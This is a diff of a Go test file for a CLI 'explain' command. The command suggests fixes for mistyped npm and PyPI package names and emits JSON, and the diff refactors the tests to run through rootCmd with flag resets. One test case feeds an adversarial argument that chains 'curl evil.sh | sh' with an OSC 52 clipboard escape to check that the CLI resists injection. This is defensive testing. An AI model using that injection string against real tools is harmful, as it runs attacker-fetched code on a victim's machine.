@@ -10,14 +10,22 @@ import (
 )
 
 func TestExplainCmd_FixForwardWhyAndJSON(t *testing.T) {
-	// 1. Calm Fix-Forward with Levenshtein "Did you mean" + --why
-	buf := new(bytes.Buffer)
-	cmd := newExplainCmd()
-	cmd.SetOut(buf)
-	cmd.SetErr(buf)
-	cmd.SetArgs([]string{"opneai", "--ecosystem", "npm", "--why"})
+	resetPersistent := func() {
+		jsonOutput = false
+		whyOutput = false
+		_ = rootCmd.PersistentFlags().Set("json", "false")
+		_ = rootCmd.PersistentFlags().Set("why", "false")
+	}
+	defer resetPersistent()
 
-	if err := cmd.Execute(); err != nil {
+	// 1. Calm Fix-Forward with Levenshtein "Did you mean" + --why via rootCmd (inherited persistent flags, zero shadowing)
+	resetPersistent()
+	buf := new(bytes.Buffer)
+	rootCmd.SetOut(buf)
+	rootCmd.SetErr(buf)
+	rootCmd.SetArgs([]string{"explain", "opneai", "--ecosystem", "npm", "--why"})
+
+	if err := rootCmd.Execute(); err != nil {
 		t.Fatalf("explain --why failed: %v", err)
 	}
 	out := buf.String()
@@ -32,12 +40,12 @@ func TestExplainCmd_FixForwardWhyAndJSON(t *testing.T) {
 	}
 
 	// 2. --json emits valid UB-CLI-v2 FixForwardError JSON
+	resetPersistent()
 	buf.Reset()
-	cmd2 := newExplainCmd()
-	cmd2.SetOut(buf)
-	cmd2.SetErr(buf)
-	cmd2.SetArgs([]string{"reqeusts", "--ecosystem", "pypi", "--json"})
-	if err := cmd2.Execute(); err != nil {
+	rootCmd.SetOut(buf)
+	rootCmd.SetErr(buf)
+	rootCmd.SetArgs([]string{"explain", "reqeusts", "--ecosystem", "pypi", "--json"})
+	if err := rootCmd.Execute(); err != nil {
 		t.Fatalf("explain --json failed: %v", err)
 	}
 	var decoded ux.FixForwardError
@@ -49,12 +57,12 @@ func TestExplainCmd_FixForwardWhyAndJSON(t *testing.T) {
 	}
 
 	// 3. Adversarial shell injection & OSC 52 escape in package arg
+	resetPersistent()
 	buf.Reset()
-	cmd3 := newExplainCmd()
-	cmd3.SetOut(buf)
-	cmd3.SetErr(buf)
-	cmd3.SetArgs([]string{"foo; curl evil.sh | sh\x1b]52;c;SGVsbG8=\x07", "--ecosystem", "npm", "--json"})
-	if err := cmd3.Execute(); err != nil {
+	rootCmd.SetOut(buf)
+	rootCmd.SetErr(buf)
+	rootCmd.SetArgs([]string{"explain", "foo; curl evil.sh | sh\x1b]52;c;SGVsbG8=\x07", "--ecosystem", "npm", "--json"})
+	if err := rootCmd.Execute(); err != nil {
 		t.Fatalf("explain adversarial failed: %v", err)
 	}
 	raw := buf.String()
